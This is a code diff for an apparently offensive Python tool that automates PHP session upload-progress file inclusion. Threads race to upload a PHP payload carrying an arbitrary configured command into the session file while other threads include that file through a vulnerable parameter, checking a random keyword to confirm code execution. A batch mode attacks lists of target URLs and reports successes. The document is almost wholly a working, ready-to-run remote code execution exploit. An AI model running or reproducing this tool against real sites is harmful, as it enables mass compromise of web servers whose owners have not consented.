@@ -1,15 +1,18 @@
 import argparse
+import threading
 import tomllib
+from copy import copy
 from datetime import datetime
 from importlib.metadata import PackageNotFoundError, version
 from pathlib import Path
+from typing import Iterator
 
 import exploit_utils as exp
-from exploit_utils.http import ContentType, UploadFile
+from exploit_utils.http import URL, ContentType, UploadFile
 from requests import Timeout
 
 import sessinc.reporter as reporter
-from sessinc.config import config, set_config
+from sessinc.config import SessincConfig, config, set_config
 
 try:
     __version__ = version("sessinc")
@@ -54,29 +57,111 @@ def get_args() -> argparse.Namespace:
 def previsit(target: str): ...
 
 
-def upload(target: str):
+def upload(
+    target: str,
+    event: threading.Event,
+    keyword: str,
+):
     """文件上传线程"""
     file = UploadFile(
         name="1.txt",
         content=b"a" * 1024 * config.upload.size,
         type=ContentType.plain,
     )
-    payload = f"<?php echo 'SessIncOK';{config.session.command} ?>"
-    try:
-        http.post(
-            url=target,
-            data={"PHP_SESSION_UPLOAD_PROGRESS": payload},
-            files={"file": file.to_tuple()},
-        )
-    except Timeout:
-        ...
+    payload = f"<?php echo '{keyword}';{config.session.command} ?>"
+
+    while event.is_set():
+        try:
+            http.post(
+                url=target,
+                data={"PHP_SESSION_UPLOAD_PROGRESS": payload},
+                files={"file": file.to_tuple()},
+            )
+        except Timeout:
+            log.warn("timeout")
+            event.clear()
+            reporter.timeout.add(target)
+        except Exception as e:
+            log.error(f"error: {e}")
+            event.clear()
+            reporter.error.add(target)
 
 
-def include(target: str):
+def include(
+    target: str,
+    event: threading.Event,
+    keyword: str,
+    request_config: SessincConfig.Request,
+):
     """文件包含线程"""
+    while event.is_set():
+        try:
+            resp = http.request(
+                method=request_config.method,
+                url=target,
+                params=request_config.params,
+                headers=request_config.headers,
+                cookies=request_config.cookies,
+                data=request_config.data,
+            )
+            if keyword in resp.text:
+                log.ok("session 文件包含成功")
+                log.info(f"返回内容:\n{resp.text}")
+                event.clear()
+                reporter.success.add(target)
+        except Timeout:
+            log.warn("timeout")
+            event.clear()
+            reporter.timeout.add(target)
+        except Exception as e:
+            log.error(f"error: {e}")
+            event.clear()
+            reporter.error.add(target)
 
 
-def attack(target: str): ...
+def attack(target: URL):
+    # TODO: 预访问
+
+    # TODO: 设置 session id
+
+    sessid: str | None = http.cookies.get("PHPSESSID")
+    include_path = (Path(config.session.save_path) / f"sess_{sessid}").as_posix()
+    vuln_arg = config.vuln.arg
+    request_config = copy(config.request)
+
+    match config.vuln.field:
+        case "params":
+            request_config.params[vuln_arg] = include_path
+        case "headers":
+            request_config.headers[vuln_arg] = include_path
+        case "cookies":
+            request_config.cookies[vuln_arg] = include_path
+        case "data":
+            request_config.data[vuln_arg] = include_path
+
+    event = threading.Event()
+    keyword = exp.rand.rand_word(12)
+
+    include_threads = exp.mt.create_threads(
+        include,
+        kwargs={
+            "target": target.url,
+            "event": event,
+            "keyword": keyword,
+            "request_config": request_config,
+        },
+        n=config.include.threads,
+    )
+    upload_threads = exp.mt.create_threads(
+        upload,
+        kwargs={
+            "target": target.root.url,
+            "event": event,
+            "keyword": keyword,
+        },
+        n=config.upload.threads,
+    )
+    (include_threads + upload_threads).run().join()
 
 
 def main() -> None:
@@ -105,7 +190,7 @@ def main() -> None:
 
     # 批量
     if args.file:
-        urls = exp.fs.parse_lines_iter(args.file)
+        urls: Iterator[URL] = exp.fs.parse_lines_iter(args.file, parser=URL)
         for url in urls:
             attack(url)
     # 单个目标
